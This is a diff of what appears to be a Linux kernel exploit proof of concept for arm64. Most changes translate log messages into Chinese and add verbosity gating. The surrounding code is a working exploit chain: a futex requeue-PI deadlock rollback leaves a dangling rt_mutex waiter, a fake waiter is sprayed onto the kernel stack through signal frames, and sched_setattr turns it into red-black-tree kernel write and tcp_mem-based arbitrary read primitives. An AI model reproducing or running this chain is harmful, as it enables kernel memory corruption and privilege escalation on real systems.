@@ -107,10 +107,12 @@ static constexpr int kWaiterCpu = 8;
 static void pin_current_to_cpu(const char *role, int cpu) {
     cpu_set_t set; CPU_ZERO(&set); CPU_SET(cpu, &set);
     if (sched_setaffinity(0, sizeof(set), &set) != 0) {
-        char b[160]; snprintf(b, sizeof(b), "[pin] %s -> cpu %d failed: %s\n", role, cpu, strerror(errno)); pstr(b);
+        char b[160]; snprintf(b, sizeof(b), "[原语1][警告] %s 绑核到 CPU %d 失败: %s\n", role, cpu, strerror(errno)); pstr(b);
         return;
     }
-    char b[96]; snprintf(b, sizeof(b), "[pin] %s -> cpu %d\n", role, cpu); pstr(b);
+    if (poc_verbose()) {
+        char b[96]; snprintf(b, sizeof(b), "[原语1][DBG] 线程绑核: %s -> CPU %d\n", role, cpu); pstr(b);
+    }
 }
 
 // 用 perf PERF_SAMPLE_REGS_INTR 采本线程内核态 SP，按 THREAD_SIZE(0x4000) 对齐推内核栈顶
@@ -126,7 +128,7 @@ static unsigned long probe_kstack_top() {
     a.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
     a.sample_regs_intr = (1ULL << 31) | (1ULL << 32); // arm64: SP=31, PC=32
     int fd = (int)syscall(SYS_perf_event_open, &a, 0, -1, -1, 0);
-    if (fd < 0) { pstr("[trace] kstack probe perf_event_open fail\n"); return 0; }
+    if (fd < 0) { pstr("[原语1][错误] kstack 探测 perf_event_open 失败\n"); return 0; }
     size_t sz = (size_t)sysconf(_SC_PAGESIZE) * 33;
     void *b = mmap(nullptr, sz, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
     if (b == MAP_FAILED) { close(fd); return 0; }
@@ -168,12 +170,15 @@ static unsigned long probe_kstack_top() {
     {
         int total = 0; for (int i = 0; i < nt; i++) total += cnt[i];
         char pb[256];
-        snprintf(pb, sizeof(pb), "[probe] best=%lx votes=%d total=%d nt=%d\n", tops[best], cnt[best], total, nt);
+        snprintf(pb, sizeof(pb), "[原语1] 内核栈探测成功: waiter_kstack_top=0x%lx (命中 %d/%d 样本, 共 %d 簇)\n",
+                 tops[best], cnt[best], total, nt);
         pstr(pb);
-        for (int i = 0; i < nt; i++) {
-            char qb[128];
-            snprintf(qb, sizeof(qb), "[probe] cluster %lx: %d\n", tops[i], cnt[i]);
-            pstr(qb);
+        if (poc_verbose()) {
+            for (int i = 0; i < nt; i++) {
+                char qb[128];
+                snprintf(qb, sizeof(qb), "[原语1][DBG] 栈簇 0x%lx: %d 次\n", tops[i], cnt[i]);
+                pstr(qb);
+            }
         }
     }
     return tops[best];
@@ -181,9 +186,9 @@ static unsigned long probe_kstack_top() {
 
 void Prim::read_rt(unsigned long addr, std::vector<unsigned long> &data, unsigned long n, int layout) {
     std::lock_guard ul(rw_mtx);
-    Print print("红黑树读");
+    Print print("原语1");
     if (layout == 2) {
-        print("2号布局是0写，无法用于读原语，请选择0或1号");
+        print.err("2 号布局为清零写，不支持读原语，请使用 layout 0 或 1");
         exit(1);
     }
     //上次读的位置不用再写
@@ -205,7 +210,7 @@ void Prim::write_rt(unsigned long addr, unsigned long val, int layout) {
 
 void Prim::cleanup_now() {
     dontuse = true;
-    Print print("Prim显式放锁");
+    Print print("原语1");
     {
         std::lock_guard lg(cv_mtx);
         cleanup = true;
@@ -213,12 +218,11 @@ void Prim::cleanup_now() {
     cv.notify_all();
     if (w.joinable()) w.join();
     if (o.joinable()) o.join();
-    cout << dec;
-    print("同次开机下次运行请设置SLOT=",SLOT);
+    print("已释放 futex-PI 锁并安全回收 Waiter/Owner 线程 (当前 SLOT=", SLOT, ")");
 }
 
 void Prim::write_rt_no_lock(unsigned long addr, unsigned long val, int layout) {
-    Print print("红黑树写");
+    Print print("原语1");
     VICTIM = addr;
     PAYLOAD = val;
     if (layout == 2) PAYLOAD = 0;
@@ -228,9 +232,10 @@ void Prim::write_rt_no_lock(unsigned long addr, unsigned long val, int layout) {
     // 诊断用：允许指定一个已初始化的静态 spinlock 区域充当 fake rt_mutex（默认仍是零 BSS 槽）
     if (auto la = getenv("LOCK_ADDR")) LOCK = std::stoul(la, nullptr, 16);
     update_waiter_layout();//修改了字段，需要先更新布局
-    cout << hex;
-    print("===== SLOT=",std::to_string(SLOT)," VICTIM=",VICTIM," PAYLOAD=",PAYLOAD," LAYOUT=",layout);
-    cout << dec;
+    print.dbg("rb_write 开始: SLOT=", SLOT,
+              " victim=", ultohex(VICTIM, true),
+              " payload=", ultohex(PAYLOAD, true),
+              " layout=", layout);
     check_addr(layout);
     WAITER = waiter_layout[layout];//再更新WAITER
     //通知涂栈
@@ -245,10 +250,10 @@ void Prim::write_rt_no_lock(unsigned long addr, unsigned long val, int layout) {
     //此后到消费完别做其他事
     consumer(); //消费
     ++SLOT;
-    print("##### 结束");
+    print.dbg("rb_write 完成 (next SLOT=", SLOT, ")");
     if (getenv("GATE_TEST") || getenv("STOP_AFTER_CONSUME")) {
         // 诊断停点：首次消费返回后不再继续下一次消费，保持现场等待主机观察
-        if (getenv("NO_GATE_LOG")) pstr("[trace] parking (NO_GATE_LOG pstr)\n");
+        if (getenv("NO_GATE_LOG")) pstr("[原语1][DBG] parking (NO_GATE_LOG pstr)\n");
         else gate_log("[trace] first sched_setattr returned, parking (STOP_AFTER_CONSUME)\n");
         for (;;) pause();
     }
@@ -257,7 +262,8 @@ void Prim::write_rt_no_lock(unsigned long addr, unsigned long val, int layout) {
 Prim::Prim() {
     // 先设置调用线程（consumer/main）的 affinity，再建 W/O，使它们继承同一 mask；W 再按需覆盖。
     pin_current_to_cpu("consumer", kConsumerCpu);
-    Print print("Prim构造");
+    Print print("原语1");
+    print("线程分核策略: consumer=CPU ", kConsumerCpu, ", waiter=CPU ", kWaiterCpu);
     //如果不是lock_free，会退化成锁，触发系统调用，影响利用链。可换成std::atomic_flag
     static_assert(std::atomic<bool>::is_always_lock_free);
     w = std::thread(&Prim::waiter, this);
@@ -269,10 +275,10 @@ Prim::Prim() {
     errno = 0;
     long r = cmp_requeue_pi(&f_wait, &f_target, 0); //触发死锁并回滚
     if (r < 0 && errno == EDEADLK) {
-        print("-EDEADLK 触发成功");
+        print("死锁回滚 (-EDEADLK) 触发成功，已构造悬垂 waiter 条件");
     }
     else {
-        print("没拿到 -EDEADLK：CMP_REQUEUE_PI 返回", r, " 错误信息：", strerror(errno));
+        print.err("未能触发 -EDEADLK: CMP_REQUEUE_PI 返回 ", r, " (", strerror(errno), ")");
         exit(1);
     }
     // E4b: -EDEADLK 成功后再把 W 的 nice 预置 19：第一次 sched_setattr 的 oldprio 已经是 139，
@@ -281,23 +287,28 @@ Prim::Prim() {
     //读这个环境变量一定要在读w_door前，不然窗口会变长，DELTA无效
     if (auto p = getenv("DELTA")) {
         delay_us = std::stoi(p);//单位是微秒
-        print("用户给定DELTA=",delay_us);
+        print("消费窗口延迟: DELTA=", delay_us, "us (用户/模式指定)");
     }
     else if (!getenv("REAL")) {
-        print("没给DELTA，默认5000微秒");
         delay_us = 5000;
+        print("消费窗口延迟: DELTA=5000us (QEMU 默认)");
     }
     else {
-        print("没给DELTA，默认20微秒");
         delay_us = 20;
+        print("消费窗口延迟: DELTA=20us (真机默认)");
     }
     //构造可变长有界读条件：把maxlen写成负数
     write_rt(LINK_TCPMEM_DATA + 4 + slide, LINK_LOCK_START + (LINK_SLOT_MAX+1)*LINK_SLOT_SIZE + slide, 0);
-    print("可变长有界读原语构建完成");
+    print("可变长有界任意读原语就绪 (已放宽 tcp_mem 读取上限)");
 }
 
 Prim::~Prim() {
-    Print print("Prim析构");
+    if (dontuse) {
+        if (w.joinable()) w.join();
+        if (o.joinable()) o.join();
+        return;
+    }
+    Print print("原语1");
     {
         std::lock_guard lg(cv_mtx);
         cleanup = true;
@@ -305,18 +316,17 @@ Prim::~Prim() {
     cv.notify_all();
     if (w.joinable()) w.join();
     if (o.joinable()) o.join();
-    cout << dec;
-    print("同次开机下次运行请设置SLOT=",SLOT);
+    print("析构放锁完成 (当前 SLOT=", SLOT, ")");
 }
 
 void Prim::waiter() {
-    Print print("W");
+    Print print("原语1");
     w_tid = my_tid();
     pin_current_to_cpu("waiter", kWaiterCpu);
     {
         unsigned long top = probe_kstack_top();
         g_kstack_top.store(top);
-        print("W kstack_top=", ultohex(top, true));
+        print.dbg("Waiter kstack_top=", ultohex(top, true));
     }
     lock_pi(&f_chain);
     w_owns_chain = true;
@@ -327,9 +337,9 @@ void Prim::waiter() {
         if (cleanup) break;
         place_stack = false;
         ul.unlock();
-        pstr("[trace] W got place_stack -> setup_altstack\n");
+        if (poc_verbose()) pstr("[原语1][DBG] W got place_stack -> setup_altstack\n");
         setup_altstack();
-        pstr("[trace] W setup_altstack done -> tgkill fill\n");
+        if (poc_verbose()) pstr("[原语1][DBG] W setup_altstack done -> tgkill fill\n");
         syscall(__NR_tgkill, getpid(), my_tid(), SIGUSR1); //涂完后自动设w_done
         // 信号返回时 rt_sigreturn 已把伪 waiter 写到内核栈；这里保持用户态自旋、不再发 syscall，
         // 否则回到 cv.wait 的新 syscall 帧会覆盖掉它还来不及被消费的内容。
@@ -339,18 +349,18 @@ void Prim::waiter() {
     }
     //收尾，防止内核读到悬垂waiter崩溃
     unlock_pi(&f_chain);
-    print("放锁收尾成功");
+    print.dbg("Waiter 线程已解锁退出");
 }
 
 void Prim::owner() {
-    Print print("O");
+    Print print("原语1");
     lock_pi(&f_target);
     o_owns_target = true;
     if (getenv("GATE_TEST")) {
         // 单变量诊断（对齐 ALN 的 owner 优先级门）：owner nice=10 → prio 130，
         // 使 sched_setattr 后 W 的 p->prio=min(139,130)=130 与伪造 waiter->prio 相等。
         if (setpriority(PRIO_PROCESS, (id_t)my_tid(), 10) != 0) {
-            print("GATE_TEST setpriority失败：", strerror(errno));
+            print.err("GATE_TEST setpriority 失败: ", strerror(errno));
             exit(1);
         }
         errno = 0;
@@ -370,7 +380,7 @@ void Prim::owner() {
     //收尾，防止内核读到悬垂waiter崩溃
     unlock_pi(&f_chain);
     unlock_pi(&f_target);
-    print("放锁收尾成功");
+    print.dbg("Owner 线程已解锁退出");
 }
 
 void Prim::consumer() {
@@ -402,13 +412,16 @@ void Prim::consumer() {
         write(prefd, pm, strlen(pm));
         fsync(prefd);
     }
-    if (getenv("NO_GATE_LOG")) pstr("[trace] after sched_setattr returned (pstr)\n");
-    else gate_log("[trace] after sched_setattr returned\n");
+    if (getenv("NO_GATE_LOG")) {
+        if (poc_verbose()) pstr("[原语1][DBG] after sched_setattr returned (pstr)\n");
+    } else {
+        gate_log("[trace] after sched_setattr returned\n");
+    }
     w_done = false; // 每次消费重新涂栈（W 据此退出用户态自旋）
     w_ready = false;
-    Print print("consumer");
+    Print print("原语1");
     if (sr < 0) {
-        print("消费失败",strerror(errno));
+        print.err("消费触发失败 (sched_setattr): ", strerror(errno));
         exit(1);
     }
 }
